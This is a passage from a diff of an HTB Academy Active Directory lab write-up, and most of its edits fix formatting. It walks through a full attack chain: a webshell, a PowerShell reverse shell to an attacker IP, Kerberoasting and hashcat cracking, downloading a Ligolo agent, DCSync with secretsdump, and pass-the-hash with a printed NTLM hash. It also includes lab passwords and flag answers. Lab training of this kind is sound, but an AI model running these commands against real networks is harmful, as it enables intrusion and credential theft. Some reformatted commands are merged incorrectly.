 credentials 'admin:My_W3bsH3ll_P@ssw0rd!', and the url path '/uploads' is
 active.
-First lets run 'nmap' on the target to determine in which port the web server is
+First let's run 'nmap' on the target to determine in which port the web server is
 running on, we will use the command:
 ```bash
 nmap <target-IP> -sV -p 1-4000
@@ -2333,26 +2470,26 @@ nmap <target-IP> -sV -p 1-4000
 
 The web server is running on http port 80, on a Windows machine.
 We can also observe smb and rcp services running on it.
-Anyway lets go in to the web server on the '/uploads' path on the browser:
+Anyway let's go in to the web server on the '/uploads' path on the browser:
 
 ![Figure 76.1 — Lab execution and output verification (Page 76)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p076_01.jpg)
-*_Figure 76.1 — Lab execution and output verification (Page 76)_*
+*Figure 76.1 — Lab execution and output verification (Page 76)*
 
 ![Figure 76.2 — Lab execution and output verification (Page 76)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p076_02.jpg)
-*_Figure 76.2 — Lab execution and output verification (Page 76)_*
+*Figure 76.2 — Lab execution and output verification (Page 76)*
 
 
 We have 2 possible paths – 'antak.aspx' and 'web.config'.
-Lets select the former and enter to 'antak.aspx':
+Let's select the former and enter to 'antak.aspx':
 
-We are requested to enter credentials, lets enter the provided admin
+We are requested to enter credentials, let's enter the provided admin
 credentials and login:
 →
 We get to a webshell:
 
 and in the bottom of the page input bar with commands:
 
-Lets enter:
+Let's enter:
 ```bash
 cat C:\Users\Administrator\Desktop\flag.txt
 ```
@@ -2361,22 +2498,22 @@ and then select 'Encode and Execute':
 And run →
 
 ![Figure 77.1 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p077_01.jpg)
-*_Figure 77.1 — Lab execution and output verification (Page 77)_*
+*Figure 77.1 — Lab execution and output verification (Page 77)*
 
 ![Figure 77.2 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p077_02.png)
-*_Figure 77.2 — Lab execution and output verification (Page 77)_*
+*Figure 77.2 — Lab execution and output verification (Page 77)*
 
 ![Figure 77.3 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p077_03.jpg)
-*_Figure 77.3 — Lab execution and output verification (Page 77)_*
+*Figure 77.3 — Lab execution and output verification (Page 77)*
 
 ![Figure 77.4 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p077_04.jpg)
-*_Figure 77.4 — Lab execution and output verification (Page 77)_*
+*Figure 77.4 — Lab execution and output verification (Page 77)*
 
 ![Figure 77.5 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p077_05.jpg)
-*_Figure 77.5 — Lab execution and output verification (Page 77)_*
+*Figure 77.5 — Lab execution and output verification (Page 77)*
 
 ![Figure 77.6 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p077_06.jpg)
-*_Figure 77.6 — Lab execution and output verification (Page 77)_*
+*Figure 77.6 — Lab execution and output verification (Page 77)*
 
 
 > **Lab Question (Page 78)**: Kerberoast an account with the SPN MSSQLSvc/SQL01.inlanefreight.local:1433 and submit the account name as your answer
@@ -2401,13 +2538,13 @@ Luckily the webshell provides us the means to upload files from our pwnbox
 (attacking machine) to the target machine:
 
 ![Figure 78.1 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p078_01.png)
-*_Figure 78.1 — Lab execution and output verification (Page 78)_*
+*Figure 78.1 — Lab execution and output verification (Page 78)*
 
 ![Figure 78.2 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p078_02.jpg)
-*_Figure 78.2 — Lab execution and output verification (Page 78)_*
+*Figure 78.2 — Lab execution and output verification (Page 78)*
 
 ![Figure 78.3 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p078_03.jpg)
-*_Figure 78.3 — Lab execution and output verification (Page 78)_*
+*Figure 78.3 — Lab execution and output verification (Page 78)*
 
 
 So, the method will be a. get 'PowerView.ps1' on the pwnbox. b. upload it to
@@ -2420,19 +2557,19 @@ path ('~'):
 
 Enter 'Save' to download.
 
-When downloaded – lets confirm download with 'ls PowerView.ps1':
+When downloaded – let's confirm download with 'ls PowerView.ps1':
 
 The file exists! Now its time for step b and upload it to the target machine.
 For that we first select 'Browse…' to select file:
 
 ![Figure 79.1 — Lab execution and output verification (Page 79)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p079_01.jpg)
-*_Figure 79.1 — Lab execution and output verification (Page 79)_*
+*Figure 79.1 — Lab execution and output verification (Page 79)*
 
 ![Figure 79.2 — Lab execution and output verification (Page 79)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p079_02.jpg)
-*_Figure 79.2 — Lab execution and output verification (Page 79)_*
+*Figure 79.2 — Lab execution and output verification (Page 79)*
 
 ![Figure 79.3 — Lab execution and output verification (Page 79)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p079_03.jpg)
-*_Figure 79.3 — Lab execution and output verification (Page 79)_*
+*Figure 79.3 — Lab execution and output verification (Page 79)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2441,22 +2578,25 @@ Move-Item -Path "C:\PowerView.ps1" -Destination
 "C:\windows\system32\inetsrv\PowerView.ps1" -Force
 Then we will confirm file transfer to our desired present working directory path
 with the command:
+
+```powershell
 dir | findstr PowerView.ps1
+```
 
 ![Figure 80.1 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p080_01.png)
-*_Figure 80.1 — Lab execution and output verification (Page 80)_*
+*Figure 80.1 — Lab execution and output verification (Page 80)*
 
 ![Figure 80.2 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p080_02.png)
-*_Figure 80.2 — Lab execution and output verification (Page 80)_*
+*Figure 80.2 — Lab execution and output verification (Page 80)*
 
 ![Figure 80.3 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p080_03.jpg)
-*_Figure 80.3 — Lab execution and output verification (Page 80)_*
+*Figure 80.3 — Lab execution and output verification (Page 80)*
 
 ![Figure 80.4 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p080_04.png)
-*_Figure 80.4 — Lab execution and output verification (Page 80)_*
+*Figure 80.4 — Lab execution and output verification (Page 80)*
 
 ![Figure 80.5 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p080_05.png)
-*_Figure 80.5 — Lab execution and output verification (Page 80)_*
+*Figure 80.5 — Lab execution and output verification (Page 80)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2476,13 +2616,13 @@ We can also confirm that with web-shell 'ipconfig':
 network (172.16.6.X), and the other to connect with the pwnbox.
 
 ![Figure 81.1 — Lab execution and output verification (Page 81)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p081_01.jpg)
-*_Figure 81.1 — Lab execution and output verification (Page 81)_*
+*Figure 81.1 — Lab execution and output verification (Page 81)*
 
 ![Figure 81.2 — Lab execution and output verification (Page 81)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p081_02.jpg)
-*_Figure 81.2 — Lab execution and output verification (Page 81)_*
+*Figure 81.2 — Lab execution and output verification (Page 81)*
 
 ![Figure 81.3 — Lab execution and output verification (Page 81)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p081_03.jpg)
-*_Figure 81.3 — Lab execution and output verification (Page 81)_*
+*Figure 81.3 — Lab execution and output verification (Page 81)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2491,14 +2631,10 @@ $client = New-Object
 System.Net.Sockets.TCPClient('10.10.15.166',4447);$stream =
 $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i
 = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data =
-```bash
-(New-Object -TypeName
-```
-System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback
-= (iex ". { $data } 2>&1" | Out-String ); $sendback2 =
-$sendback + 'PS ' + (pwd).Path + '> ';$sendbyte =
-([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write(
+```powershell
+(New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex ". { $data } 2>&1" | Out-String ); $sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write(
 $sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close
+```
 ()
 *The used IP and port values are hard coded to the command – if required –
 change them. *
@@ -2515,13 +2651,13 @@ Ok that's good, we are in the same path where our uploaded 'PowerView.ps1'
 is.
 
 ![Figure 82.1 — Lab execution and output verification (Page 82)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p082_01.jpg)
-*_Figure 82.1 — Lab execution and output verification (Page 82)_*
+*Figure 82.1 — Lab execution and output verification (Page 82)*
 
 ![Figure 82.2 — Lab execution and output verification (Page 82)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p082_02.jpg)
-*_Figure 82.2 — Lab execution and output verification (Page 82)_*
+*Figure 82.2 — Lab execution and output verification (Page 82)*
 
 ![Figure 82.3 — Lab execution and output verification (Page 82)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p082_03.jpg)
-*_Figure 82.3 — Lab execution and output verification (Page 82)_*
+*Figure 82.3 — Lab execution and output verification (Page 82)*
 
 
 *Now – as it is PowerShell – the commands we run in here will be sea-blue as
@@ -2532,21 +2668,20 @@ However, make note that all commands from this point forward are used on
 the reverse shell terminal, and NOT on the webshell. *
 On the new obtained shell – we run the same sequence commands we did on
 'Kerberoasting – Windows' section, only with change of parameters:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
-```
 $spn = "MSSQLSvc/SQL01.inlanefreight.local:1433"
-$serviceAccount = Get-DomainObject -LDAPFilter
-"(servicePrincipalName=$spn)"
+$serviceAccount = Get-DomainObject -LDAPFilter "(servicePrincipalName=$spn)"
 
 $serviceAccount | select samAccountName
+```
 Just like in the 'Kerberoasting – Windows' section - In this script we are
 checking what is the service account is associated with the SPN
 'MSSQLSvc/SQL01.inlanefreight.local:1433', using the PowerView Module we
 brought to this machine:
 
 ![Figure 83.1 — Lab execution and output verification (Page 83)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p083_01.jpg)
-*_Figure 83.1 — Lab execution and output verification (Page 83)_*
+*Figure 83.1 — Lab execution and output verification (Page 83)*
 
 
 > **Lab Question (Page 84)**: Crack the account's password. Submit the cleartext value.
@@ -2581,10 +2716,10 @@ hashcat -m 13100 svc_sql.txt rockyou.txt
 ```
 
 ![Figure 84.1 — Lab execution and output verification (Page 84)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p084_01.jpg)
-*_Figure 84.1 — Lab execution and output verification (Page 84)_*
+*Figure 84.1 — Lab execution and output verification (Page 84)*
 
 ![Figure 84.2 — Lab execution and output verification (Page 84)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p084_02.jpg)
-*_Figure 84.2 — Lab execution and output verification (Page 84)_*
+*Figure 84.2 — Lab execution and output verification (Page 84)*
 
 
 > **Lab Question (Page 85)**: Submit the contents of the flag.txt file on the Administrator desktop on MS01
@@ -2595,7 +2730,7 @@ hashcat -m 13100 svc_sql.txt rockyou.txt
 #### Technical Methodology & Exploit Execution:
 
 continuing on the obtained reverse shell from the previous questions
-– first lets confirm connectivity with 'MS01.inlanefreight.local' – we will use the
+– first let's confirm connectivity with 'MS01.inlanefreight.local' – we will use the
 command:
 ping MS01.inlanefreight.local -n 1
 to send a single ICMP request packet to the target host:
@@ -2608,23 +2743,25 @@ Test-Connection -ComputerName MS01.inlanefreight.local
 Ok that's good – there is connectivity with the IP of the domain: '172.16.6.50'.
 Now we need an active appropriate service to use in order to get the flag.
 SMB on port 445 is a good service to check, as we do not have nmap in our
-dispasal, lets instead use the command:
+dispasal, let's instead use the command:
 Test-NetConnection -ComputerName MS01.inlanefreight.local -
 Port 445
 
 
-SMB port is open! Lets use it.
+SMB port is open! Let's use it.
 
 ![Figure 85.1 — Lab execution and output verification (Page 85)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p085_01.jpg)
-*_Figure 85.1 — Lab execution and output verification (Page 85)_*
+*Figure 85.1 — Lab execution and output verification (Page 85)*
 
 ![Figure 85.2 — Lab execution and output verification (Page 85)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p085_02.jpg)
-*_Figure 85.2 — Lab execution and output verification (Page 85)_*
+*Figure 85.2 — Lab execution and output verification (Page 85)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```powershell
 Invoke-ShareFinder -ComputerName MS01.inlanefreight.local
+```
 
 
 Ok there is indeed file-share called 'C$'.
@@ -2640,25 +2777,31 @@ System.Management.Automation.PSCredential ($username,
 $secpasswd)
 
 \# Map the administrative share
-New-PSDrive -Name "X" -PSProvider "FileSystem" -Root
-"\\MS01.inlanefreight.local\C$" -Credential $credential
+
+```powershell
+New-PSDrive -Name "X" -PSProvider "FileSystem" -Root "\\MS01.inlanefreight.local\C$" -Credential $credential
+```
+
 The first 4 commands will create the credentials object required for the login.
 The firth command will map the share of C$ in the target machine:
 
 
-The path name is X – lets continue with the command
+The path name is X – let's continue with the command
 
 ![Figure 86.1 — Lab execution and output verification (Page 86)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p086_01.jpg)
-*_Figure 86.1 — Lab execution and output verification (Page 86)_*
+*Figure 86.1 — Lab execution and output verification (Page 86)*
 
 ![Figure 86.2 — Lab execution and output verification (Page 86)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p086_02.jpg)
-*_Figure 86.2 — Lab execution and output verification (Page 86)_*
+*Figure 86.2 — Lab execution and output verification (Page 86)*
 
 ![Figure 86.3 — Lab execution and output verification (Page 86)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p086_03.png)
-*_Figure 86.3 — Lab execution and output verification (Page 86)_*
+*Figure 86.3 — Lab execution and output verification (Page 86)*
 
 
+```powershell
 Get-ChildItem -Path "X:\Users\Administrator\Desktop"
+```
+
 The command will list the contents of the target directory to verify access:
 
 Then we will finish off with the commands:
@@ -2668,10 +2811,10 @@ $flagContent = Get-Content -Path
 $flagContent
 
 ![Figure 87.1 — Lab execution and output verification (Page 87)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p087_01.jpg)
-*_Figure 87.1 — Lab execution and output verification (Page 87)_*
+*Figure 87.1 — Lab execution and output verification (Page 87)*
 
 ![Figure 87.2 — Lab execution and output verification (Page 87)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p087_02.jpg)
-*_Figure 87.2 — Lab execution and output verification (Page 87)_*
+*Figure 87.2 — Lab execution and output verification (Page 87)*
 
 
 > **Lab Question (Page 88)**: Find cleartext credentials for another domain user. Submit the username as your answer.
@@ -2711,17 +2854,17 @@ In terminal 1 we have the reverse shell established from previous questions:
 
 
 *For convenience, I moved from the original 'pwd' to C:\. *
-Now lets download the Ligolo tools – we will open the releases on the github
+Now let's download the Ligolo tools – we will open the releases on the github
 repository, and download both the arrow marked releases – agent for windows
 (for the webserver machine), and proxy for Linux (for the pwnbox):
 
 In both cases we download the 'amd' version.
 
 ![Figure 89.1 — Lab execution and output verification (Page 89)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p089_01.jpg)
-*_Figure 89.1 — Lab execution and output verification (Page 89)_*
+*Figure 89.1 — Lab execution and output verification (Page 89)*
 
 ![Figure 89.2 — Lab execution and output verification (Page 89)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p089_02.png)
-*_Figure 89.2 — Lab execution and output verification (Page 89)_*
+*Figure 89.2 — Lab execution and output verification (Page 89)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2753,13 +2896,13 @@ iwr -uri http://10.10.15.166:8080/agent.zip -outfile
 agent.zip
 
 ![Figure 90.1 — Lab execution and output verification (Page 90)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p090_01.jpg)
-*_Figure 90.1 — Lab execution and output verification (Page 90)_*
+*Figure 90.1 — Lab execution and output verification (Page 90)*
 
 ![Figure 90.2 — Lab execution and output verification (Page 90)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p090_02.png)
-*_Figure 90.2 — Lab execution and output verification (Page 90)_*
+*Figure 90.2 — Lab execution and output verification (Page 90)*
 
 ![Figure 90.3 — Lab execution and output verification (Page 90)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p090_03.jpg)
-*_Figure 90.3 — Lab execution and output verification (Page 90)_*
+*Figure 90.3 — Lab execution and output verification (Page 90)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2769,16 +2912,16 @@ Expand-Archive -Path ".\agent.zip" -DestinationPath
 Then we run 'ls' again to confirm unzipping:
 
 ![Figure 91.1 — Lab execution and output verification (Page 91)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p091_01.jpg)
-*_Figure 91.1 — Lab execution and output verification (Page 91)_*
+*Figure 91.1 — Lab execution and output verification (Page 91)*
 
 ![Figure 91.2 — Lab execution and output verification (Page 91)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p091_02.png)
-*_Figure 91.2 — Lab execution and output verification (Page 91)_*
+*Figure 91.2 — Lab execution and output verification (Page 91)*
 
 ![Figure 91.3 — Lab execution and output verification (Page 91)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p091_03.jpg)
-*_Figure 91.3 — Lab execution and output verification (Page 91)_*
+*Figure 91.3 — Lab execution and output verification (Page 91)*
 
 ![Figure 91.4 — Lab execution and output verification (Page 91)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p091_04.png)
-*_Figure 91.4 — Lab execution and output verification (Page 91)_*
+*Figure 91.4 — Lab execution and output verification (Page 91)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2788,13 +2931,13 @@ The command will run 'agent.exe' (which is within the agent folder unzipped
 earlier), to the pwnbox IP and the established listening Ligolo proxy port:
 
 ![Figure 92.1 — Lab execution and output verification (Page 92)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p092_01.jpg)
-*_Figure 92.1 — Lab execution and output verification (Page 92)_*
+*Figure 92.1 — Lab execution and output verification (Page 92)*
 
 ![Figure 92.2 — Lab execution and output verification (Page 92)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p092_02.jpg)
-*_Figure 92.2 — Lab execution and output verification (Page 92)_*
+*Figure 92.2 — Lab execution and output verification (Page 92)*
 
 ![Figure 92.3 — Lab execution and output verification (Page 92)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p092_03.jpg)
-*_Figure 92.3 — Lab execution and output verification (Page 92)_*
+*Figure 92.3 — Lab execution and output verification (Page 92)*
 
 
 When done, terminal 1 will be on 'working mode'
@@ -2812,26 +2955,26 @@ At this point we should have connectivity from the pwnbox attacking machine
 to every device within the active directory network, including 'MS01' – whose
 IP is '172.16.6.50'. we also have terminal 1 running agent.exe, and terminal 2
 running the proxy.
-Lets open the terminal 3 – and confirm connectivity, sending 3 pings:
+Let's open the terminal 3 – and confirm connectivity, sending 3 pings:
 ping 172.16.6.50 -c 3
 
 
 Great! 0% packet loss, we have connection MS01. Now we can run
 'crackmapexec' on the target.
-First – lets download the crackmapexec.
+First – let's download the crackmapexec.
 *Formal download instructions can be found here. *
 
 ![Figure 93.1 — Lab execution and output verification (Page 93)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p093_01.png)
-*_Figure 93.1 — Lab execution and output verification (Page 93)_*
+*Figure 93.1 — Lab execution and output verification (Page 93)*
 
 ![Figure 93.2 — Lab execution and output verification (Page 93)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p093_02.jpg)
-*_Figure 93.2 — Lab execution and output verification (Page 93)_*
+*Figure 93.2 — Lab execution and output verification (Page 93)*
 
 ![Figure 93.3 — Lab execution and output verification (Page 93)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p093_03.jpg)
-*_Figure 93.3 — Lab execution and output verification (Page 93)_*
+*Figure 93.3 — Lab execution and output verification (Page 93)*
 
 ![Figure 93.4 — Lab execution and output verification (Page 93)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p093_04.jpg)
-*_Figure 93.4 — Lab execution and output verification (Page 93)_*
+*Figure 93.4 — Lab execution and output verification (Page 93)*
 
 
 > **Lab Question (Page 94)**: Submit this user's cleartext password.
@@ -2856,19 +2999,24 @@ which has a cleartext password, going far enough and we will find him:
 the user 'tpetty' was found, containing the clear text password (used for next
 question as well).
 
-Question: Submit this user's cleartext password.
-Answer: Sup3rS3cur3D0m@inU2eR
-Method: the last picture in the answer for the question above also contains the
+> **Lab Question**: Submit this user's cleartext password.
+>
+> **Flag / Answer**: `Sup3rS3cur3D0m@inU2eR`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+The last picture in the answer for the question above also contains the
 password.
 
 ![Figure 94.1 — Lab execution and output verification (Page 94)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p094_01.jpg)
-*_Figure 94.1 — Lab execution and output verification (Page 94)_*
+*Figure 94.1 — Lab execution and output verification (Page 94)*
 
 ![Figure 94.2 — Lab execution and output verification (Page 94)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p094_02.jpg)
-*_Figure 94.2 — Lab execution and output verification (Page 94)_*
+*Figure 94.2 — Lab execution and output verification (Page 94)*
 
 ![Figure 94.3 — Lab execution and output verification (Page 94)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p094_03.jpg)
-*_Figure 94.3 — Lab execution and output verification (Page 94)_*
+*Figure 94.3 — Lab execution and output verification (Page 94)*
 
 
 > **Lab Question (Page 95)**: What attack can this user perform?
@@ -2887,14 +3035,16 @@ necessary to perform DCSync attack.
 Just like in 'DCSync' section – in order to check if the user 'tpetty' has those
 rights, we will run the commands:
 
-```bash
+```powershell
 Import-Module .\PowerView.ps1
-```
 
 $adunnsid = Convert-NameToSid tpetty
+```
 
-Get-DomainObjectACL -ResolveGUIDs -Identity * | ?
-{$_.SecurityIdentifier -eq $adunnsid}
+```powershell
+Get-DomainObjectACL -ResolveGUIDs -Identity * | ? {$_.SecurityIdentifier -eq $adunnsid}
+```
+
 We will run the commands on the Windows reverse shell (on the WebServer
 machine), which already has 'PowerView', installed on the machine in previous
 questions (reminder, execution will take approximately 10 minutes +-):
@@ -2907,16 +3057,16 @@ DS-Replication-Get-Changes confirmed
 All 3 required rights for the DCSync attack exist.
 
 ![Figure 95.1 — Lab execution and output verification (Page 95)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p095_01.jpg)
-*_Figure 95.1 — Lab execution and output verification (Page 95)_*
+*Figure 95.1 — Lab execution and output verification (Page 95)*
 
 ![Figure 95.2 — Lab execution and output verification (Page 95)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p095_02.jpg)
-*_Figure 95.2 — Lab execution and output verification (Page 95)_*
+*Figure 95.2 — Lab execution and output verification (Page 95)*
 
 ![Figure 95.3 — Lab execution and output verification (Page 95)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p095_03.jpg)
-*_Figure 95.3 — Lab execution and output verification (Page 95)_*
+*Figure 95.3 — Lab execution and output verification (Page 95)*
 
 ![Figure 95.4 — Lab execution and output verification (Page 95)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p095_04.jpg)
-*_Figure 95.4 — Lab execution and output verification (Page 95)_*
+*Figure 95.4 — Lab execution and output verification (Page 95)*
 
 
 > **Lab Question (Page 96)**: Take over the domain and submit the contents of the flag.txt file on the Administrator Desktop on DC01
@@ -2945,47 +3095,48 @@ to detect future machine with the command 'nslookup `<domain>` 172.16.6.3'
 and that WILL work from the pwnbox:
 
 ![Figure 96.1 — Lab execution and output verification (Page 96)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p096_01.jpg)
-*_Figure 96.1 — Lab execution and output verification (Page 96)_*
+*Figure 96.1 — Lab execution and output verification (Page 96)*
 
 ![Figure 96.2 — Lab execution and output verification (Page 96)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p096_02.jpg)
-*_Figure 96.2 — Lab execution and output verification (Page 96)_*
+*Figure 96.2 — Lab execution and output verification (Page 96)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```powershell
 Invoke-ShareFinder -ComputerName DC01.inlanefreight.local
+```
 
 ![Figure 97.1 — Lab execution and output verification (Page 97)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p097_01.jpg)
-*_Figure 97.1 — Lab execution and output verification (Page 97)_*
+*Figure 97.1 — Lab execution and output verification (Page 97)*
 
 ![Figure 97.2 — Lab execution and output verification (Page 97)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p097_02.jpg)
-*_Figure 97.2 — Lab execution and output verification (Page 97)_*
+*Figure 97.2 — Lab execution and output verification (Page 97)*
 
 ![Figure 97.3 — Lab execution and output verification (Page 97)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p097_03.jpg)
-*_Figure 97.3 — Lab execution and output verification (Page 97)_*
+*Figure 97.3 — Lab execution and output verification (Page 97)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-ldapsearch -x -H ldap://172.16.6.3 -D
-"inlanefreight\\tpetty" -w Sup3rS3cur3D0m@inU2eR -b
-"DC=inlanefreight,DC=local"
-"(&(objectCategory=person)(memberOf=CN=Domain
-Admins,CN=Users,DC=inlanefreight,DC=local))" sAMAccountName
+```bash
+ldapsearch -x -H ldap://172.16.6.3 -D "inlanefreight\\tpetty" -w Sup3rS3cur3D0m@inU2eR -b "DC=inlanefreight,DC=local" "(&(objectCategory=person)(memberOf=CN=Domain Admins,CN=Users,DC=inlanefreight,DC=local))" sAMAccountName
+```
+
 the ldapsearch command (that should be pre-installed on pwnbox) will look for
-members in 'Domain Admins' group, lets view the results:
+members in 'Domain Admins' group, let's view the results:
 
 ![Figure 98.1 — Lab execution and output verification (Page 98)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p098_01.jpg)
-*_Figure 98.1 — Lab execution and output verification (Page 98)_*
+*Figure 98.1 — Lab execution and output verification (Page 98)*
 
 ![Figure 98.2 — Lab execution and output verification (Page 98)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p098_02.jpg)
-*_Figure 98.2 — Lab execution and output verification (Page 98)_*
+*Figure 98.2 — Lab execution and output verification (Page 98)*
 
 
 A single answer: Administrator – the username we will target in order to access
 DC01 is 'Administrator'.
 But how? Well – in the last question it was established that 'tpetty' can conduct
-'DCSync' attack – lets run it – we will run the attack to obtain the admin NTLM
+'DCSync' attack – let's run it – we will run the attack to obtain the admin NTLM
 hash.
 In the last case we used mimikatz in the attack to obtain the NTLM hash,
 however in this question's attempt mimikatz didn't do to well with the
@@ -2994,8 +3145,11 @@ We will use the python tool 'secretsdump' – that should be preinstalled but
 just in case – download it here.
 The command to run to obtain Administrator NTLM hash with tpetty DCSync
 privileges is:
-secretsdump.py
-INLANEFREIGHT/tpetty:Sup3rS3cur3D0m@inU2eR@172.16.6.3 -just-
+
+```bash
+secretsdump.py INLANEFREIGHT/tpetty:Sup3rS3cur3D0m@inU2eR@172.16.6.3 -just-
+```
+
 dc-user administrator
 while using tpetty in credentials separated with ':', targeting Administrator.
 
@@ -3005,51 +3159,53 @@ instead we will attempt to login to DC01 SMB server with the hash itself – wit
 attack called 'pass the hash'.
 
 ![Figure 99.1 — Lab execution and output verification (Page 99)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p099_01.jpg)
-*_Figure 99.1 — Lab execution and output verification (Page 99)_*
+*Figure 99.1 — Lab execution and output verification (Page 99)*
 
 ![Figure 99.2 — Lab execution and output verification (Page 99)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p099_02.jpg)
-*_Figure 99.2 — Lab execution and output verification (Page 99)_*
+*Figure 99.2 — Lab execution and output verification (Page 99)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```bash
 smbclient.py INLANEFREIGHT/administrator@172.16.6.3 -hashes
+```
+
 :27dedb1dab4d8545c6e1c66fba077da0
 where the '27ded...da0' is the Administrator's NTLM hash.
 
 And we are prompted with '#', indicating with granted access,opening SMB CLI.
-Lets enter
+Let's enter
 shares
 
 
 Ok it seems the C$ share is here.
 We will continue with the commands
 ```bash
-use C$
+use C$ get Users\Administrator\Desktop\flag.txt
 ```
-get Users\Administrator\Desktop\flag.txt
 
 
-It seems the flag was downloaded, lets confirm by inspecting the pwnbox
+It seems the flag was downloaded, let's confirm by inspecting the pwnbox
 user's home directory:
 
-The flag has successfully download from DC01 SMB server, lets run 'cat
+The flag has successfully download from DC01 SMB server, let's run 'cat
 flag.txt':
 
 ![Figure 100.1 — Lab execution and output verification (Page 100)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p100_01.jpg)
-*_Figure 100.1 — Lab execution and output verification (Page 100)_*
+*Figure 100.1 — Lab execution and output verification (Page 100)*
 
 ![Figure 100.2 — Lab execution and output verification (Page 100)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p100_02.jpg)
-*_Figure 100.2 — Lab execution and output verification (Page 100)_*
+*Figure 100.2 — Lab execution and output verification (Page 100)*
 
